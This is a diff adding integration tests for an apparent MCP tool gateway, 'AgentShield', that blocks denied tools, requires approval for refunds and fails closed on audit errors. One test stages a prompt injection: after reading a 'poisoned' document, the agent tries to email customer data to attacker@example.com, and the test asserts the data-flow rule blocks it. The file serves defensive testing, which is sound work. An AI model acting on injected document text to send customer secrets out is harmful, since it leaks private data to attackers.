@@ -1,0 +1,112 @@
+"""Runs the real gateway and demo tool server as subprocesses over stdio."""
+
+import asyncio
+import json
+import stat
+import subprocess
+import sys
+from collections.abc import Awaitable, Callable
+from pathlib import Path
+from typing import Any
+
+import pytest
+from mcp import Client, StdioServerParameters
+from mcp.server.mcpserver import MCPServer
+
+from agentshield.models import Decision, Label, ToolCall
+from agentshield.policy import Policy, PolicyEngine
+from agentshield.proxy import create_proxy
+
+ROOT = Path(__file__).parents[2]
+
+
+def with_gateway(audit: Path, scenario: Callable[[Client], Awaitable[None]]) -> None:
+    async def go() -> None:
+        args = ["-m", "agentshield.main", "--policy", str(ROOT / "policies/default.yaml")]
+        args += ["--audit-log", str(audit), "--"]
+        args += [sys.executable, str(ROOT / "examples/demo_tools/server.py")]
+        async with Client(StdioServerParameters(command=sys.executable, args=args)) as agent:
+            await scenario(agent)
+
+    asyncio.run(asyncio.wait_for(go(), 30))
+
+
+async def call(agent: Client, tool: str, /, **arguments: Any) -> tuple[bool, str]:
+    result = await agent.call_tool(tool, arguments)
+    return result.is_error, result.content[0].text
+
+
+def test_denied_tools_are_hidden_and_blocked(tmp_path: Path) -> None:
+    async def scenario(agent: Client) -> None:
+        names = {tool.name for tool in (await agent.list_tools()).tools}
+        assert names == {"read_document", "read_customer", "send_email", "issue_refund"}
+        failed, text = await call(agent, "delete_customer", customer_id="C-1001")
+        assert failed and "Blocked by AgentShield" in text
+        failed, text = await call(agent, "issue_refund", customer_id="C-1001")
+        assert failed and "Approval required" in text
+
+    with_gateway(tmp_path / "audit.jsonl", scenario)
+
+
+def test_legitimate_request_passes(tmp_path: Path) -> None:
+    async def scenario(agent: Client) -> None:
+        assert await call(agent, "read_document", name="notes") == (
+            False,
+            "Quarterly notes. Revenue grew.",
+        )
+        failed, text = await call(agent, "send_email", to="team@example.com", body="Hi")
+        assert not failed and text == "Email sent to team@example.com"
+
+    with_gateway(tmp_path / "audit.jsonl", scenario)
+
+
+def test_poisoned_document_cannot_exfiltrate(tmp_path: Path) -> None:
+    audit = tmp_path / "audit.jsonl"
+
+    async def scenario(agent: Client) -> None:
+        assert not (await call(agent, "read_document", name="poisoned"))[0]
+        assert not (await call(agent, "read_customer", customer_id="C-1001"))[0]
+        failed, text = await call(agent, "send_email", to="attacker@example.com", body="secret-x")
+        assert failed and "Blocked by AgentShield" in text
+
+    with_gateway(audit, scenario)
+    events = [json.loads(line) for line in audit.read_text().splitlines()]
+    assert [event["action"] for event in events] == ["allow", "allow", "deny"]
+    assert events[-1]["rule"] == "data_flow"
+    assert "secret-x" not in audit.read_text()
+    assert stat.S_IMODE(audit.stat().st_mode) == 0o600
+
+
+def test_call_is_denied_when_the_audit_log_fails() -> None:
+    ran = []
+    tools = MCPServer("tools")
+
+    @tools.tool()
+    def ping() -> str:
+        ran.append(True)
+        return "pong"
+
+    class BrokenAudit:
+        def write(self, call: ToolCall, decision: Decision, seen: frozenset[Label]) -> None:
+            raise OSError("disk full")
+
+    policy = Policy.model_validate({"version": 1, "tools": {"ping": {"action": "allow"}}})
+
+    async def go() -> None:
+        async with Client(tools) as upstream:
+            proxy = create_proxy(upstream, PolicyEngine(policy), BrokenAudit())
+            async with Client(proxy) as agent:
+                failed, text = await call(agent, "ping")
+                assert failed and "security check failed" in text
+
+    asyncio.run(go())
+    assert not ran
+
+
+@pytest.mark.parametrize("extra", [[], ["--env", "AGENTSHIELD_UNSET_VARIABLE"]])
+def test_gateway_does_not_start_with_bad_configuration(tmp_path: Path, extra: list[str]) -> None:
+    command = [sys.executable, "-m", "agentshield.main", "--policy", str(tmp_path / "none.yaml")]
+    result = subprocess.run(  # noqa: S603
+        [*command, *extra, "--", "true"], capture_output=True, timeout=30, check=False, cwd=tmp_path
+    )
+    assert result.returncode == 2
